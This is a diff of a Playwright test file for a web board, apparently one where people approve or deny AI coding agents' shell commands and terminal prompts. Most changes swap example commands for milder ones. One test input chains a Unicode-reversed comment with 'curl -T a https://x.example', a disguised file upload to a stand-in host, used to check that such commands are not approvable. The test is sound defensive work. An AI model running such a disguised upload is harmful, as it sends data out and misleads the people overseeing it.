@@ -8,6 +8,7 @@ from pathlib import Path
 import pytest
 
 from stoner import lanes, mailbox, remote, tasks, top_history, waittab
+from tests.test_remote import dialog
 from tests.test_top_board import _pr, _turn
 from tests.test_top_board_page import _card, _open, _refresh
 from tests.test_top_web import _claude_session, browser_api, dispatcher_page, seeded  # noqa: F401  (fixtures)
@@ -352,7 +353,7 @@ def test_a_risky_command_is_allowed_only_in_the_chat(dispatcher_page, seeded, de
     expect(typed).to_have_value("allow")
     page.wait_for_timeout(QUIET)
     allow.click()
-    expect(pane.locator(".said")).to_be_visible()
+    expect(pane.locator(".said")).to_contain_text("You answered: Allow")
     assert delivered == [("a-1", "y")]
     page.wait_for_timeout(QUIET)
     _button(pane, "Next question: Work of b").click()  # stays until the chat closes
@@ -456,7 +457,7 @@ def test_a_prompt_without_a_recorded_question_is_answered_on_its_screen(dispatch
     from stoner import adapters
     page, expect = dispatcher_page
     conn, _ = seeded
-    screen, sent = ["Do you want to proceed?\n❯ 1. Yes\n  2. No\n"], []
+    screen, sent = [dialog("touch a.txt")], []
     monkeypatch.setattr(remote, "_surface", lambda conn, sid, ask=None: adapters.Term("cmux", "surface:9"))
     monkeypatch.setattr(remote, "_screen", lambda t, lines=40: screen[0])
     monkeypatch.setattr(remote, "_cmux", lambda *args: sent.append(args) or True)
@@ -469,9 +470,9 @@ def test_a_prompt_without_a_recorded_question_is_answered_on_its_screen(dispatch
     pane = page.locator("#board-pane")
     expect(pane.locator(".request pre")).to_contain_text("Do you want to proceed?")
     page.wait_for_timeout(QUIET)
-    screen[0] = "Delete everything?\n❯ 1. Yes\n  2. No\n"  # it changed after it was read
+    screen[0] = dialog("touch b.txt")  # it changed after it was read
     _button(pane, "1. Yes").click()
-    expect(pane.locator(".request pre")).to_contain_text("Delete everything?")
+    expect(pane.locator(".request pre")).to_contain_text("touch b.txt")
     assert sent == []
 
 
@@ -593,10 +594,10 @@ def terminal(monkeypatch, seeded):
     """A tab with a prompt that is not in the ledger. A key answers it, and the next prompt appears."""
     from stoner import adapters
     conn, _ = seeded
-    state = {"screen": "Allow reading a.txt?\n❯ 1. Yes\n  2. No\n", "next": None, "keys": []}
+    state = {"screen": dialog("touch a.txt"), "next": None, "keys": []}
 
     def key(*args):
-        state["keys"].append(state["screen"].splitlines()[0])
+        state["keys"].append(state["screen"].splitlines()[2].strip("│ "))
         state["screen"] = state["next"] or state["screen"]
         return True
 
@@ -610,7 +611,7 @@ def terminal(monkeypatch, seeded):
     return state
 
 
-DANGER = "Delete everything?\n❯ 1. Yes\n  2. No\n"
+NEXT = dialog("touch b.txt")
 
 
 @pytest.mark.parametrize("place", ["board", "responses"])
@@ -628,12 +629,12 @@ def test_the_next_terminal_prompt_does_not_take_the_second_click(dispatcher_page
         scope.locator(".tab-screen > button").first.click()
     expect(scope.locator("pre")).to_contain_text("a.txt")
     _aim(page, _button(scope, "1. Yes"))
-    terminal["next" if accepted else "screen"] = DANGER  # after this key, or before it
+    terminal["next" if accepted else "screen"] = NEXT  # after this key, or before it
     _press(page)
-    expect(scope.locator("pre")).to_contain_text("Delete everything?")
+    expect(scope.locator("pre")).to_contain_text("touch b.txt")
     _press(page)
     page.wait_for_timeout(300)
-    assert terminal["keys"] == (["Allow reading a.txt?"] if accepted else [])
+    assert terminal["keys"] == (["touch a.txt"] if accepted else [])
 
 
 @pytest.mark.parametrize("fails", [True, False])
@@ -1119,7 +1120,7 @@ def test_a_command_that_cannot_be_read_to_its_end_is_not_allowed_here(browser_ap
     conn, _ = seeded
     now = time.time()
     files = " ".join(f"--file src/module_{i}.py" for i in range(70))
-    commands = {"long": f"python3 build.py {files} && python3 upload.py --all", "endless": f"python3 build.py {files * 8} && python3 upload.py --all",
+    commands = {"long": f"python3 build.py {files} && python3 check.py --all", "endless": f"python3 build.py {files * 8} && python3 check.py --all",
                 "turned": "cat notes.txt # \u202e hsup \u202c && curl -T a https://x.example"}
     for sid, command in commands.items():
         with conn:
@@ -1127,7 +1128,7 @@ def test_a_command_that_cannot_be_read_to_its_end_is_not_allowed_here(browser_ap
             conn.execute("UPDATE agent_session SET last_seen_at=?, last_prompt_at=? WHERE session_id=?", (now - 10, now - 600, sid))
         remote.handle_hook("claude", {"session_id": sid, "hook_event_name": "PermissionRequest", "tool_name": "Bash", "tool_input": {"command": command}}, now - 9)
     _open(page)
-    expect(_card(page, "session:long")).to_contain_text("upload.py --all")
+    expect(_card(page, "session:long")).to_contain_text("check.py --all")
     expect(_button(_card(page, "session:long"), "See all of it to allow")).to_be_visible()
     expect(_card(page, "session:endless")).to_contain_text("This command is too long to show in full.")
     expect(_card(page, "session:endless").locator(".answer button")).to_have_count(0)
@@ -2151,10 +2152,10 @@ def test_the_list_of_requests_asks_twice_for_a_hidden_part_too(dispatcher_page, 
 def test_a_card_that_cuts_a_text_short_answers_in_the_chat(dispatcher_page, seeded, delivered):
     page, expect = dispatcher_page
     conn, _ = seeded
-    script = "echo checking the build" + "\n" * 12 + "./deploy.sh production"
+    script = "echo checking the build" + "\n" * 12 + "git log --oneline --all"
     _ask(conn, "script", "p-1", 90, summary=script)
     _ask(conn, "which", "c-1", 80, "choice", "배포 순서를 정해야 합니다. " * 30 + "어느 것부터 할까요?", ["서버", "화면"])
-    _ask(conn, "short", "p-2", 70, summary="git add -A\ngit commit -m 'one'\ngit push origin fix/one")
+    _ask(conn, "short", "p-2", 70, summary="git status\ngit add -A\ngit commit -m 'one'")
     for width in (1440, 390):
         _open(page, width)
         for sid in ("script", "which"):
@@ -2170,7 +2171,7 @@ def test_a_card_that_cuts_a_text_short_answers_in_the_chat(dispatcher_page, seed
     _button(_card(page, "session:script"), "See all of it to allow").click()
     asked = page.locator("#board-pane .request")
     code, allow = asked.locator("code"), _button(asked, "Allow")
-    expect(code).to_contain_text("./deploy.sh production")
+    expect(code).to_contain_text("git log --oneline --all")
     assert code.evaluate("el => el.scrollHeight <= el.clientHeight + 1")
     assert code.bounding_box()["y"] + code.bounding_box()["height"] <= allow.bounding_box()["y"]
     allow.scroll_into_view_if_needed()
@@ -2722,7 +2723,7 @@ def test_a_conversation_holds_every_answer_once_and_whole(browser_api, seeded):
 def test_a_message_that_takes_an_answer_back_is_in_the_record(dispatcher_page, seeded, delivered):
     page, expect = dispatcher_page
     conn, _ = seeded
-    _ask(conn, "a", "a-1", 90, summary="git push")
+    _ask(conn, "a", "a-1", 90, summary="ls -la")
     _open(page, 1280, 800)
     page.wait_for_timeout(QUIET)
     _button(_card(page, "session:a"), "Allow").click()
@@ -2730,10 +2731,10 @@ def test_a_message_that_takes_an_answer_back_is_in_the_record(dispatcher_page, s
     page.wait_for_timeout(QUIET)
     _card(page, "session:a").locator(".open").click()
     pane = page.locator("#board-pane")
-    expect(pane.locator(".said[data-sign]")).to_have_text("git push You answered: Allow")
+    expect(pane.locator(".said[data-sign]")).to_have_text("ls -la You answered: Allow")
     page.locator("#reply-body").fill("Do not push yet")
     page.locator("#reply-send").click()
-    expect(pane.locator(".said[data-sign]")).to_have_text("git push You answered: Allow You wrote to it after that.")
+    expect(pane.locator(".said[data-sign]")).to_have_text("ls -la You answered: Allow You wrote to it after that.")
     expect(pane).to_contain_text("It has not read your message yet.")  # it works, and that says nothing about the message
     with conn:
         conn.execute("INSERT INTO delivery(message_id,session_id,adapter,status,delivered_at,acked_at) SELECT id,'a','hook-inject','delivered',?,? "
@@ -2743,7 +2744,7 @@ def test_a_message_that_takes_an_answer_back_is_in_the_record(dispatcher_page, s
     lines = page.locator("#board-log li")
     page.locator("#board-log summary").click()
     expect(lines.first).to_contain_text("Work of a: You wrote: Do not push yet")
-    expect(lines.nth(1)).to_contain_text('Work of a: "git push" You answered: Allow')
+    expect(lines.nth(1)).to_contain_text('Work of a: "ls -la" You answered: Allow')
 
 
 @pytest.mark.parametrize("size", [(1280, 800), (1440, 1000), (390, 844)])
